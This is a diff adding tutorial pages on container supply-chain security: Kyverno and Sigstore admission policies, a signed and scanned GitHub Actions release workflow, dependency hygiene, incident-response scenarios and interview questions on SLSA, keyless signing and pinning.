+        <!-- ============================================ -->
+        <h2 id="admission-control">6. Admission Control: Verify Before It Runs</h2>
+
+        <p>Signing is pointless if nobody checks. An <strong>admission controller</strong> is a webhook or built-in plugin the Kubernetes API server calls before it stores an object; it can reject a Pod whose image is not signed by the identity you expect. RBAC, Pod Security and other cluster controls are covered in <a href="../kubernetes-core/security.html">Kubernetes Security</a>.</p>
+
+        <table>
+            <thead>
+                <tr><th>Option</th><th>Verifies signatures?</th><th>Runs where</th><th>Best for</th></tr>
+            </thead>
+            <tbody>
+                <tr><td>Kyverno <code>ImageValidatingPolicy</code></td><td>Yes: cosign, Notary, attestations</td><td>Kyverno webhook</td><td>Teams already on Kyverno; signatures plus CEL rules on attestations</td></tr>
+                <tr><td>Sigstore policy-controller <code>ClusterImagePolicy</code></td><td>Yes: cosign keyless and keys, attestations</td><td>policy-controller webhook</td><td>Sigstore-only clusters that want a small, focused controller</td></tr>
+                <tr><td><code>ValidatingAdmissionPolicy</code> (GA in 1.30)</td><td>No: cannot fetch from registries</td><td>Inside the API server (CEL)</td><td>Field rules: allowed registries, digest required, no <code>:latest</code></td></tr>
+            </tbody>
+        </table>
+
+        <h3 id="kyverno-1-20-imagevalidatingpolicy">Kyverno 1.20: ImageValidatingPolicy</h3>
+        <div class="card card-warning">
+            <p><strong>Kyverno 1.20 removed the legacy engine.</strong> The <code>kyverno.io/v1</code> <code>ClusterPolicy</code> and <code>Policy</code> kinds (including their <code>verifyImages</code> rules) were deprecated in 1.19 and in 1.20 no longer execute, and new or updated ones are rejected. Image verification now uses <code>ImageValidatingPolicy</code> with <strong><code>apiVersion: policies.kyverno.io/v1</code></strong>. Migrate before you upgrade: legacy policies stop enforcing silently from the workload's point of view.</p>
+        </div>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">kyverno-verify-images.yaml</span>
+                <span class="tag tag-blue">YAML</span>
+            </div>
+            <pre><code>apiVersion: policies.kyverno.io/v1
+kind: ImageValidatingPolicy
+metadata:
+  name: require-signed-acme-images
+spec:
+  validationActions: [Deny]          # start with [Audit] in a new cluster
+  failurePolicy: Fail
+  webhookConfiguration:
+    timeoutSeconds: 15
+  matchConstraints:
+    resourceRules:
+      - apiGroups: ['']
+        apiVersions: ['v1']
+        resources: ['pods']
+        operations: ['CREATE', 'UPDATE']
+  matchImageReferences:
+    - glob: 'ghcr.io/acme/*'
+  validationConfigurations:
+    mutateDigest: true                # rewrite tag to the verified digest
+    verifyDigest: true
+    required: true
+  attestors:
+    - name: release
+      cosign:
+        keyless:
+          identities:
+            - issuer: 'https://token.actions.githubusercontent.com'
+              subjectRegExp: '^https://github\.com/acme/web/\.github/workflows/release\.yml@refs/(heads/main|tags/v.*)$'
+        ctlog:
+          url: 'https://rekor.sigstore.dev'
+  validations:
+    - expression: &gt;-
+        images.containers.map(image, verifyImageSignatures(image, [attestors.release])).all(e, e &gt; 0)
+      message: 'image is not signed by the acme/web release workflow'</code></pre>
+        </div>
+        <p>To also require a signed SBOM or vulnerability attestation, add an <code>attestations</code> entry (for example <code>intoto: {type: https://spdx.dev/Document}</code>) and a second validation that calls <code>verifyAttestationSignatures(image, attestations.sbom, [attestors.release])</code>.</p>
+
+        <h3 id="sigstore-policy-controller-clusterimagepolicy">Sigstore policy-controller: ClusterImagePolicy</h3>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">cluster-image-policy.yaml</span>
+                <span class="tag tag-blue">YAML</span>
+            </div>
+            <pre><code>apiVersion: policy.sigstore.dev/v1beta1
+kind: ClusterImagePolicy
+metadata:
+  name: acme-release-signed
+spec:
+  images:
+    - glob: 'ghcr.io/acme/**'
+  authorities:
+    - keyless:
+        url: https://fulcio.sigstore.dev
+        identities:
+          - issuer: https://token.actions.githubusercontent.com
+            subjectRegExp: '^https://github\.com/acme/web/\.github/workflows/release\.yml@refs/(heads/main|tags/v.*)$'
+      ctlog:
+        url: https://rekor.sigstore.dev
+  # mode: warn                        # admit but warn while rolling out</code></pre>
+        </div>
+        <p>policy-controller only enforces in namespaces that opt in with <code>kubectl label namespace prod policy.sigstore.dev/include=true</code>. Images that match no policy are <strong>denied by default</strong> (the <code>no-match-policy</code> setting in the <code>config-policy-controller</code> ConfigMap), so add policies for system images before labelling a namespace.</p>
+
+        <h3 id="validatingadmissionpolicy-rules-that-need-no-signature">ValidatingAdmissionPolicy: rules that need no signature</h3>
+        <p>VAP evaluates CEL inside the API server: no webhook to keep available, no network calls. It cannot verify signatures, but it is the cheapest way to enforce image hygiene everywhere.</p>
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">image-hygiene-vap.yaml</span>
+                <span class="tag tag-blue">YAML</span>
+            </div>
+            <pre><code>apiVersion: admissionregistration.k8s.io/v1
+kind: ValidatingAdmissionPolicy
+metadata:
+  name: image-hygiene
+spec:
+  failurePolicy: Fail
+  matchConstraints:
+    resourceRules:
+      - apiGroups: ['']
+        apiVersions: ['v1']
+        operations: ['CREATE', 'UPDATE']
+        resources: ['pods']
+  variables:
+    - name: images
+      expression: &gt;-
+        object.spec.containers.map(c, c.image) +
+        (has(object.spec.initContainers) ? object.spec.initContainers.map(c, c.image) : [])
+  validations:
+    - expression: &gt;-
+        variables.images.all(i, i.startsWith('ghcr.io/acme/') || i.startsWith('registry.k8s.io/'))
+      message: 'images must come from ghcr.io/acme/ or registry.k8s.io/'
+    - expression: "variables.images.all(i, i.contains('@sha256:'))"
+      message: 'images must be pinned by digest (name@sha256:...)'
+    - expression: "variables.images.all(i, !i.split('@')[0].endsWith(':latest'))"
+      message: 'the :latest tag is not allowed'
+---
+apiVersion: admissionregistration.k8s.io/v1
+kind: ValidatingAdmissionPolicyBinding
+metadata:
+  name: image-hygiene-prod
+spec:
+  policyName: image-hygiene
+  validationActions: [Deny]            # [Warn, Audit] for a dry run
+  matchResources:
+    namespaceSelector:
+      matchLabels:
+        env: production</code></pre>
+        </div>
+        <p>Matching Pods catches every controller (Deployment, Job, operators) because they all create Pods, but the error then appears in the ReplicaSet's events, not in <code>kubectl apply</code>. Add a second rule on <code>deployments</code> and <code>statefulsets</code> (images under <code>object.spec.template.spec</code>) if you want developers to see the rejection immediately. Ephemeral debug containers arrive through the <code>pods/ephemeralcontainers</code> subresource and need their own rule.</p>
+
+        <!-- ============================================ -->
+        <!-- 7. End-to-end -->
+        <!-- ============================================ -->
+        <h2 id="end-to-end">7. End-to-End Example: Build, Sign, Attest, Scan, Admit</h2>
+
+        <p>One workflow builds the image with BuildKit provenance and SBOM, scans it, and only if the scan passes signs the digest keylessly and attaches a signed SPDX SBOM. The cluster then admits only images signed by this exact workflow. Every Action is pinned to a full commit SHA. For Dockerfile and image basics see <a href="../containers/docker.html">Docker</a>.</p>
+
+        <h3 id="e2e-workflow">The workflow</h3>
+
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">.github/workflows/release.yml</span>
+                <span class="tag tag-blue">YAML</span>
+            </div>
+            <pre><code>name: release
+
+on:
+  push:
+    branches: [main]
+    tags: ['v*']
+
+permissions: {}                          # nothing unless a job asks
+
+jobs:
+  release:
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read                     # checkout
+      packages: write                    # push to GHCR
+      id-token: write                    # OIDC token for Fulcio (keyless signing)
+      security-events: write             # upload SARIF to code scanning
+    env:
+      IMAGE: ghcr.io/acme/web            # lowercase: registries reject uppercase names
+    steps:
+      - name: Harden runner
+        uses: step-security/harden-runner@2729a7c62761011636927c1fdd6ae297c79cf96c # v2.24.1
+        with:
+          egress-policy: audit           # switch to block + allowed-endpoints once learned
+
+      - name: Checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+
+      - name: Set up Buildx
+        uses: docker/setup-buildx-action@f87e5991a6d7451dcb8d9637bfbc97413f497069 # v4.4.1
+
+      - name: Log in to GHCR
+        uses: docker/login-action@8aa5831fb8d48d8f76594c7ddde61ae58019f550 # v4.8.0
+        with:
+          registry: ghcr.io
+          username: ${{ github.actor }}
+          password: ${{ secrets.GITHUB_TOKEN }}
+
+      - name: Image metadata
+        id: meta
+        uses: docker/metadata-action@dc802804100637a589fabce1cb79ff13a1411302 # v6.2.0
+        with:
+          images: ${{ env.IMAGE }}
+          tags: |
+            type=sha
+            type=ref,event=branch
+            type=semver,pattern={{version}}
+
+      - name: Build and push (provenance + SBOM)
+        id: build
+        uses: docker/build-push-action@c3c9e263c25d99ce0380d002d59b67737d91b0dc # v7.4.0
+        with:
+          context: .
+          push: true
+          tags: ${{ steps.meta.outputs.tags }}
+          labels: ${{ steps.meta.outputs.labels }}
+          provenance: mode=max
+          sbom: true
+
+      - name: Scan image (fail on CRITICAL)
+        uses: aquasecurity/trivy-action@ed142fd0673e97e23eac54620cfb913e5ce36c25 # v0.36.0
+        with:
+          image-ref: ${{ env.IMAGE }}@${{ steps.build.outputs.digest }}
+          format: sarif
+          output: trivy.sarif
+          severity: CRITICAL
+          ignore-unfixed: true
+          exit-code: '1'
+
+      - name: Upload SARIF
+        if: ${{ !cancelled() }}            # upload findings even when the scan failed the job
+        uses: github/codeql-action/upload-sarif@536ab0cf61cdc964bbc218ac93b5274e7c297b2c # v4.39.7
+        with:
+          sarif_file: trivy.sarif
+
+      - name: Install cosign
+        uses: sigstore/cosign-installer@881c63bd87e38389154debd8331404ce7ca8a3ab # v4.1.4
+        with:
+          cosign-release: 'v3.1.7'
+
+      - name: Sign image by digest (keyless)
+        env:
+          DIGEST: ${{ steps.build.outputs.digest }}
+        run: cosign sign --yes "${IMAGE}@${DIGEST}"
+
+      - name: Generate SPDX SBOM
+        uses: anchore/sbom-action@dfcb83b97731532d72be422cbc51ee64adb6fd56 # v0.24.4
+        with:
+          image: ${{ env.IMAGE }}@${{ steps.build.outputs.digest }}
+          format: spdx-json
+          output-file: sbom.spdx.json
+          upload-artifact: false
+
+      - name: Attest SBOM
+        env:
+          DIGEST: ${{ steps.build.outputs.digest }}
+        run: cosign attest --yes --type spdxjson --predicate sbom.spdx.json "${IMAGE}@${DIGEST}"</code></pre>
+        </div>
+
+        <div class="card card-info">
+            <h4>Why this order</h4>
+            <ul>
+                <li><strong>Scan before sign.</strong> The image is pushed so Trivy can scan it by digest, but if Trivy finds a fixable CRITICAL the job stops before signing. The unsigned image sits in the registry and the cluster refuses it. Signing means "passed the pipeline", not just "was built here".</li>
+                <li><strong>Digest everywhere.</strong> <code>steps.build.outputs.digest</code> is the index digest that holds the image plus BuildKit's attestations; scan, sign and attest all use it, so nothing can be swapped between steps.</li>
+                <li><strong>Values through <code>env:</code>.</strong> The digest reaches the shell as an environment variable, not an inline <code>${{ }}</code>, which keeps the injection-safe habit even for trusted values.</li>
+                <li><strong>No secrets beyond <code>GITHUB_TOKEN</code>.</strong> GHCR uses the job token; Sigstore uses the OIDC token. There is nothing long-lived to steal.</li>
+            </ul>
+        </div>
+
+        <h3 id="e2e-cluster-policy">The cluster policy</h3>
+        <p>The certificate cosign gets from Fulcio names this workflow file and ref, for example <code>https://github.com/acme/web/.github/workflows/release.yml@refs/heads/main</code>. That string is what the cluster pins:</p>
+
+        <div class="code-block">
+            <div class="code-header">
+                <span class="filename">admit-only-release-workflow.yaml</span>
+                <span class="tag tag-blue">YAML</span>
+            </div>
+            <pre><code>apiVersion: policies.kyverno.io/v1
+kind: ImageValidatingPolicy
+metadata:
+  name: admit-only-acme-web-release
+spec:
+  validationActions: [Deny]
+  failurePolicy: Fail
+  webhookConfiguration:
+    timeoutSeconds: 15
+  matchConstraints:
+    resourceRules:
+      - apiGroups: ['']
+        apiVersions: ['v1']
+        resources: ['pods']
+        operations: ['CREATE', 'UPDATE']
+  matchImageReferences:
+    - glob: 'ghcr.io/acme/web*'
+  validationConfigurations:
+    mutateDigest: true
+    verifyDigest: true
+    required: true
+  attestors:
+    - name: release
+      cosign:
+        keyless:
+          identities:
+            - issuer: 'https://token.actions.githubusercontent.com'
+              subjectRegExp: '^https://github\.com/acme/web/\.github/workflows/release\.yml@refs/(heads/main|tags/v.*)$'
+        ctlog:
+          url: 'https://rekor.sigstore.dev'
+  attestations:
+    - name: sbom
+      intoto:
+        type: 'https://spdx.dev/Document'
+  validations:
+    - expression: &gt;-
+        images.containers.map(image, verifyImageSignatures(image, [attestors.release])).all(e, e &gt; 0)
+      message: 'ghcr.io/acme/web must be signed by release.yml on main or a v* tag'
+    - expression: &gt;-
+        images.containers.map(image, verifyAttestationSignatures(image, attestations.sbom, [attestors.release])).all(e, e &gt; 0)
+      message: 'ghcr.io/acme/web must carry a signed SPDX SBOM from the release workflow'</code></pre>
+        </div>
+        <p>Test it before enforcing: deploy with <code>validationActions: [Audit]</code>, check the policy reports, then run <code>kubectl run t --image=ghcr.io/acme/web:latest</code> with an image built on a feature branch and confirm it is rejected. Pair it with the VAP in section 6 so non-<code>acme</code> registries and <code>:latest</code> are blocked too.</p>
+
+        <!-- ============================================ -->
+        <!-- 8. Dependencies and source -->
+        <!-- ============================================ -->
+        <h2 id="dependencies-and-source">8. Dependencies and Source</h2>
+
+        <h3 id="reproducible-hash-checked-installs">Reproducible, hash-checked installs</h3>
+        <table>
+            <thead>
+                <tr><th>Ecosystem</th><th>Lockfile</th><th>CI install that refuses drift</th></tr>
+            </thead>
+            <tbody>
+                <tr><td>npm</td><td><code>package-lock.json</code> (integrity hashes)</td><td><code>npm ci</code>: installs exactly the lockfile, fails if it disagrees with <code>package.json</code>. Add <code>--ignore-scripts</code> where you can to block install-time malware.</td></tr>
+                <tr><td>pip</td><td><code>requirements.txt</code> with <code>--hash=sha256:...</code> (from <code>pip-compile --generate-hashes</code> or <code>uv pip compile --generate-hashes</code>)</td><td><code>pip install --require-hashes -r requirements.txt</code>: every package, including transitive ones, must match a pinned hash</td></tr>
+                <tr><td>Go</td><td><code>go.sum</code> + checksum database</td><td><code>go mod download</code> verifies against <code>sum.golang.org</code></td></tr>
+                <tr><td>Containers</td><td><code>FROM image@sha256:...</code></td><td>Dependabot or Renovate bumps the digest in a reviewed PR</td></tr>
+            </tbody>
+        </table>
+
+        <h3 id="registry-proxies-stop-dependency-confusion">Registry proxies stop dependency confusion</h3>
+        <p>Point every build at one internal proxy (Artifactory, Nexus, AWS CodeArtifact, Google Artifact Registry remote repositories) that serves internal packages and caches public ones. Never let a client query two indexes and pick the highest version: <code>pip --extra-index-url</code> does exactly that. In npm, bind your scope to the internal registry with <code>@acme:registry=https://npm.internal.acme.com/</code> in <code>.npmrc</code>, and reserve your internal names on the public registry. A proxy also gives you one place to block a known-bad version and to keep builds working when the public registry is down.</p>
+
+        <h3 id="update-bots">Update bots</h3>
+        <p><strong>Dependabot</strong> is built into GitHub; <strong>Renovate</strong> runs anywhere and offers grouping, auto-merge rules, <code>minimumReleaseAge</code> and digest pinning (<code>pinDigests</code>, <code>helpers:pinGitHubActionDigests</code>). Either way: small, frequent, reviewed updates beat a yearly upgrade under CVE pressure, and a cooldown of a few days avoids adopting a freshly hijacked release.</p>
+
+        <h3 id="gate-new-dependencies-in-the-pr">Gate new dependencies in the PR</h3>
+        <pre><code>name: dependency-review
+on: pull_request
+permissions:
+  contents: read
+jobs:
+  review:
+    runs-on: ubuntu-24.04
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - uses: actions/dependency-review-action@bbc44d14a204704ccc493733616cd1e93a0321ec # v5.0.1
+        with:
+          fail-on-severity: high
+          deny-licenses: AGPL-3.0-only</code></pre>
+        <p>dependency-review-action diffs the dependency graph between base and head and fails the PR on newly added vulnerable or disallowed packages, before they reach <code>main</code>.</p>
+
+        <h3 id="openssf-scorecard">OpenSSF Scorecard</h3>
+        <p>Scorecard grades a repository on a set of automated checks (Pinned-Dependencies, Token-Permissions, Branch-Protection, Dangerous-Workflow, Code-Review, Signed-Releases and others). Run it on your own repositories with <code>ossf/scorecard-action</code> (v2.6.0, pinned by SHA <code>23f22cd43608bae7a1f1fa2603d7314dee9538a5</code>) to track hygiene, and look up a dependency's score at <code>scorecard.dev</code> before adopting it.</p>
+
+        <h3 id="protect-the-source">Protect the source</h3>
+        <div class="point">
+            <div class="point-num">1</div>
+            <div class="point-content">
+                <div class="point-title">Branch protection or rulesets on <code>main</code></div>
+                Require pull requests, at least one approval from someone other than the author (SLSA Source L4 calls this two-party review), passing status checks, up-to-date branches, and no force pushes or deletions. Include administrators.
+            </div>
+        </div>
+        <div class="point">
+            <div class="point-num">2</div>
+            <div class="point-content">
+                <div class="point-title">CODEOWNERS</div>
+                Require owner review for sensitive paths: <code>/.github/workflows/ @acme/platform-security</code>, <code>/deploy/ @acme/sre</code>. A workflow change is a production change.
+            </div>
+        </div>
+        <div class="point">
+            <div class="point-num">3</div>
+            <div class="point-content">
+                <div class="point-title">Signed commits</div>
+                Require signed commits (SSH, GPG or Sigstore <code>gitsign</code> keyless) so an author field cannot be spoofed. Signing proves who committed; review proves someone else agreed.
+            </div>
+        </div>
+        <div class="point">
+            <div class="point-num">4</div>
+            <div class="point-content">
+                <div class="point-title">Tag and release protection</div>
+                Restrict who can create <code>v*</code> tags and enable immutable releases, so a release cannot be re-pointed: the control that kept trivy-action <code>0.35.0</code> clean.
+            </div>
+        </div>
+
+        <!-- ============================================ -->
+        <!-- 9. Scenarios -->
+        <!-- ============================================ -->
+        <h2 id="scenarios">9. Scenarios</h2>
+
+        <div class="scenario">
+            <div class="scenario-header">
+                <span class="icon">!!</span>
+                <span class="title">Scenario: An Action You Use Has Been Compromised</span>
+            </div>
+            <div class="scenario-body">
+                <p><strong>Situation:</strong> An advisory says a popular scanner Action had its tags re-pointed to an infostealer between 17:43 and 05:40 UTC yesterday. Forty of your repositories reference it.</p>
+
+                <h3 id="contain" class="heading-sm">Contain:</h3>
+                <div class="scenario-step"><span class="step-num">1.</span> Find every use: <code>gh search code 'aquasecurity/trivy-action' --owner acme</code>, plus internal composite Actions and reusable workflows that wrap it.</div>
+                <div class="scenario-step"><span class="step-num">2.</span> Stop new runs: pin all references to the advisory's known-good SHA (or remove the step), and block the Action in the organization's allowed-actions policy until fixed.</div>
+                <div class="scenario-step"><span class="step-num">3.</span> Classify each reference: a full SHA to a commit from before the attack was not affected; a tag reference that ran inside the window must be treated as compromised.</div>
+
+                <h3 id="rotate-and-audit" class="heading-sm">Rotate and audit:</h3>
+                <div class="scenario-step"><span class="step-num">4.</span> List runs in the window: <code>gh run list -R acme/web --created '2026-03-19..2026-03-20' --json databaseId,workflowName,headBranch</code>. Save their logs before retention deletes them.</div>
+                <div class="scenario-step"><span class="step-num">5.</span> Rotate every secret those jobs could read: repository, environment and organization secrets, PATs, registry tokens, cloud keys and anything on self-hosted runners. Rotate all at once, then revoke: the Trivy attacker kept access because the first rotation was not atomic. The job's <code>GITHUB_TOKEN</code> expired with the job, but anything it pushed in that time did not.</div>
+                <div class="scenario-step"><span class="step-num">6.</span> Hunt for use: cloud audit logs (CloudTrail <code>AssumeRoleWithWebIdentity</code> and the actions that followed), new deploy keys, new repositories (the Trivy payload created <code>tpcp-docs</code> repos), outbound calls to the advisory's domains from runner egress logs.</div>
+                <div class="scenario-step"><span class="step-num">7.</span> Treat artifacts built in the window as untrusted: rebuild them from clean runs and re-sign; stop admitting the old digests.</div>
+                <p><strong>Afterwards:</strong> SHA pins enforced by a linter, harden-runner in block mode, OIDC roles instead of stored keys (a stolen OIDC token is useless minutes later), and a cooldown on Action updates.</p>
+            </div>
+        </div>
+
+        <div class="scenario">
+            <div class="scenario-header">
+                <span class="icon">!!</span>
+                <span class="title">Scenario: Admission Blocks a Deploy at 2 a.m.</span>
+            </div>
+            <div class="scenario-body">
+                <p><strong>Situation:</strong> A hotfix rollout is stuck. The ReplicaSet events say <code>admission webhook denied the request: image is not signed by the acme/web release workflow</code>. The image was built by CI an hour ago.</p>
+
+                <h3 id="diagnose" class="heading-sm">Diagnose:</h3>
+                <div class="scenario-step"><span class="step-num">1.</span> Get the exact reference the Pod used: <code>kubectl get rs -n web -o jsonpath='{.items[*].spec.template.spec.containers[*].image}'</code>. If it is a tag, resolve it to a digest; make sure you are checking the same digest the cluster saw.</div>
+                <div class="scenario-step"><span class="step-num">2.</span> Run the same check yourself: <code>cosign verify ghcr.io/acme/web@sha256:... --certificate-identity-regexp '&lt;policy regex&gt;' --certificate-oidc-issuer https://token.actions.githubusercontent.com</code>.</div>
+                <div class="scenario-step"><span class="step-num">3.</span> If that fails, see who actually signed (diagnosis only): <code>cosign verify ghcr.io/acme/web@sha256:... --certificate-identity-regexp '.*' --certificate-oidc-issuer-regexp '.*' | jq '.[].optional'</code> and compare the Subject and Issuer with the policy.</div>
+                <div class="scenario-step"><span class="step-num">4.</span> Common mismatches: the hotfix was built from <code>refs/heads/hotfix-123</code> (not allowed by the regex); the workflow file was renamed or the build moved into a reusable workflow (the identity becomes the reusable workflow's path); a typo in the issuer; the image was signed by tag after someone re-pushed; or the signature step was skipped because the scan failed.</div>
+                <div class="scenario-step"><span class="step-num">5.</span> If verification works locally but not in the cluster: Kyverno cannot reach Rekor, TUF or the registry (egress policy, private registry credentials), or the webhook timed out. Check the Kyverno admission controller logs.</div>
+
+                <h3 id="resolve" class="heading-sm">Resolve:</h3>
+                <div class="scenario-step"><span class="step-num">6.</span> Preferred: rebuild through the allowed path (merge the hotfix to <code>main</code> or cut a <code>v*</code> tag) and deploy the new signed digest, or roll back to the last admitted digest.</div>
+                <div class="scenario-step"><span class="step-num">7.</span> Break-glass, if your process allows it: a narrow, time-boxed Kyverno <code>PolicyException</code> (<code>policies.kyverno.io/v1</code>) for that one namespace and image, approved and logged, with a ticket to remove it. Never switch the whole policy to <code>Audit</code> at 2 a.m.</div>
+                <p><strong>Afterwards:</strong> test policy changes against real digests in CI with the Kyverno CLI, and document which refs are allowed to produce deployable images.</p>
+            </div>
+        </div>
+
+        <div class="scenario">
+            <div class="scenario-header">
+                <span class="icon">!!</span>
+                <span class="title">Scenario: Critical CVE in a Base Image</span>
+            </div>
+            <div class="scenario-body">
+                <p><strong>Situation:</strong> A critical OpenSSL CVE is announced. Security asks which of your 300 production images are affected, by end of day.</p>
+
+                <h3 id="find-affected-images" class="heading-sm">Find affected images:</h3>
+                <div class="scenario-step"><span class="step-num">1.</span> List what is actually running: <code>kubectl get pods -A -o jsonpath='{range .items[*]}{.status.containerStatuses[*].imageID}{"\n"}{end}' | sort -u</code> gives the running digests, which is what matters, not what the manifests say.</div>
+                <div class="scenario-step"><span class="step-num">2.</span> For each digest, pull its signed SBOM (<code>cosign verify-attestation --type spdxjson ...</code>) or BuildKit SBOM, and scan it: <code>grype sbom:./sbom.spdx.json --only-fixed</code>, or search the SBOMs for the package purl. If SBOMs are already indexed in a tool such as Dependency-Track or GUAC, this is one query.</div>
+                <div class="scenario-step"><span class="step-num">3.</span> For images without SBOMs, scan directly with <code>trivy image</code>, and record them as a gap to fix.</div>
+
+                <h3 id="fix-and-roll-out" class="heading-sm">Fix and roll out:</h3>
+                <div class="scenario-step"><span class="step-num">4.</span> Bump the base image digest (<code>FROM ...@sha256:</code>) once the vendor ships a fix; Dependabot or Renovate will open the PRs if they track the docker ecosystem. Rebuild through the normal signed pipeline: no hand-built images.</div>
+                <div class="scenario-step"><span class="step-num">5.</span> Roll out by blast radius (internet-facing first) through your normal canary or GitOps flow, and confirm with a rescan of the new digests.</div>
+                <div class="scenario-step"><span class="step-num">6.</span> No fix available yet: assess reachability (is the vulnerable function used? is the library even loaded?). If not exploitable, publish a VEX <code>not_affected</code> statement with the justification so scanners stop failing builds; if exploitable, mitigate (WAF rule, disable the feature, network policy) and track the fix.</div>
+                <p><strong>Afterwards:</strong> minimal or distroless base images to shrink the surface, a scheduled rebuild so images do not age for months, and an SBOM for every image so the next "are we affected?" takes minutes.</p>
+            </div>
+        </div>
+
+        <!-- ============================================ -->
+        <!-- 10. Interview Questions -->
+        <!-- ============================================ -->
+        <h2 id="interview-questions">10. Interview Questions</h2>
+
+        <div class="qa">
+            <div class="q">Q1: Explain the SLSA Build levels. What does a platform need for L3?</div>
+            <div class="a">
+                <p>L1: provenance exists and is generated automatically, but it can be forged. L2: a hosted build platform generates and <strong>signs</strong> provenance, so it cannot be edited after the build. L3: hardened builds, where runs cannot influence each other and the signing key is unreachable from user-defined steps, so even a malicious build script cannot forge provenance. On GitHub, artifact attestations give L2; running the build and attestation in a shared reusable workflow gives L3 (the older SLSA GitHub generator also gave L3 but is archived). SLSA v1.2 also adds a separate Source track (L1 version controlled to L4 two-party review).</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q2: What is the difference between an SBOM and provenance?</div>
+            <div class="a">
+                <p>An SBOM lists <strong>what is inside</strong> an artifact: packages, versions, licenses. Provenance records <strong>how it was made</strong>: builder, source commit, workflow, parameters. You use the SBOM to answer "are we affected by CVE-X?" and provenance to answer "was this built by our pipeline from our repo?". Both should be signed attestations bound to the image digest; an unsigned SBOM in a bucket proves nothing.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q3: How does keyless signing work, and what are you actually trusting?</div>
+            <div class="a">
+                <p>The signer gets an OIDC token from its identity provider, generates an ephemeral key, and Fulcio issues a short-lived certificate binding that key to the identity (for CI, the workflow path and ref). The signature and certificate are recorded in the Rekor transparency log, whose timestamp proves the signature was made while the certificate was valid, so the key can be thrown away. You trust the OIDC issuer to authenticate correctly, Fulcio to issue only for valid tokens, and Rekor's public log to expose any mis-issuance. The roots for these come from Sigstore's TUF repository. There is no private key to leak or rotate.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q4: Why pin GitHub Actions to a SHA instead of a version tag?</div>
+            <div class="a">
+                <p>Tags are mutable: whoever controls the Action's repository can move <code>v4</code> or even <code>v4.2.1</code> to new code, and your next run executes it with your secrets. That is exactly how the 2025 tj-actions and 2026 trivy-action compromises spread. A full 40-character SHA is content-addressed and cannot be re-pointed. Keep a <code># vX.Y.Z</code> comment so Dependabot can still propose updates. The caveat: a SHA protects you from changes, not from a bad commit you choose, and composite Actions may fetch unpinned code internally, so add review, a cooldown and egress control.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q5: Why is <code>pull_request_target</code> dangerous?</div>
+            <div class="a">
+                <p>It runs with the base repository's secrets and a write token, even for fork PRs, because it is meant for trusted automation like labelling. If the workflow checks out the PR head and runs anything from it (install scripts, tests, a Makefile), the fork author gets code execution with your secrets. Build untrusted code with <code>pull_request</code> (no secrets for forks), and if you need privileges afterwards, hand artifacts to a separate <code>workflow_run</code> job that treats them as data. Also avoid interpolating PR fields into <code>run:</code>; pass them through <code>env:</code>.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q6: When verifying a keyless signature, what must you check, and what goes wrong if you don't?</div>
+            <div class="a">
+                <p>Both the <strong>certificate identity</strong> (for GitHub, <code>https://github.com/ORG/REPO/.github/workflows/FILE@REF</code>) and the <strong>OIDC issuer</strong> (<code>https://token.actions.githubusercontent.com</code>), plus the transparency log entry. A valid signature alone proves nothing, because anyone can get a Fulcio certificate for their own workflow or email. A loose regex like <code>github.com/acme</code> also matches <code>acme-evil</code>; anchor with <code>^...$</code> and escape dots. Pin the ref too, otherwise any branch, including a malicious PR branch with write access, can produce admissible images.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q7: Kyverno ImageValidatingPolicy or Kubernetes ValidatingAdmissionPolicy?</div>
+            <div class="a">
+                <p>Both, for different jobs. VAP runs CEL inside the API server: no webhook to keep alive, no network calls, ideal for field rules such as allowed registries, digest required, no <code>:latest</code>. It <strong>cannot verify signatures</strong> because it cannot fetch from registries or Rekor. Kyverno's <code>ImageValidatingPolicy</code> (<code>policies.kyverno.io/v1</code>, the required kind since 1.20 removed legacy <code>ClusterPolicy</code>) runs as a webhook that fetches signatures and attestations and verifies them, and can mutate tags to digests. The cost is a component that must be highly available: with <code>failurePolicy: Fail</code>, a Kyverno outage blocks deploys.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q8: A critical CVE is reported in your image but there is no fix. What do you do?</div>
+            <div class="a">
+                <p>First assess exploitability: is the vulnerable package actually loaded, is the function reachable, is the attack vector exposed? If it is not exploitable, record a <strong>VEX</strong> statement (<code>not_affected</code> with a justification such as <code>vulnerable_code_not_in_execute_path</code>), sign it, and feed it to Trivy or Grype so builds pass while the finding stays visible and auditable. If it is exploitable, mitigate (remove the package, switch base image, network policy, WAF rule, disable the feature), set a review date, and track the upstream fix. Scanners with <code>--ignore-unfixed</code> keep the CI gate on fixable issues, but that is a gate policy, not a risk decision.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q9: How do you scope an AWS IAM role trusted by GitHub OIDC?</div>
+            <div class="a">
+                <p>In the trust policy, require <code>token.actions.githubusercontent.com:aud</code> = <code>sts.amazonaws.com</code> and a <code>StringEquals</code> on <code>:sub</code> that names the repository and either an environment (<code>repo:acme/web:environment:production</code>) or a branch (<code>repo:acme/web:ref:refs/heads/main</code>). Without a <code>sub</code> condition, any GitHub repository can assume the role. Prefer environment-scoped subjects for deploy roles, because the environment adds required reviewers and branch restrictions. Give each role only the permissions that job needs, and use separate roles for build and deploy.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q10: Why deploy and sign by digest instead of tag?</div>
+            <div class="a">
+                <p>A tag is a pointer that can be moved after you test, scan or sign it; a digest is the hash of the content. Signing a tag means verifying "whatever the tag points to now", which an attacker with push access can change. Sign by digest, deploy by digest (Kyverno <code>mutateDigest</code> can rewrite tags at admission), and enforce digests with a VAP rule. Tags remain fine as human-readable labels.</p>
+            </div>
+        </div>
+
+        <div class="qa">
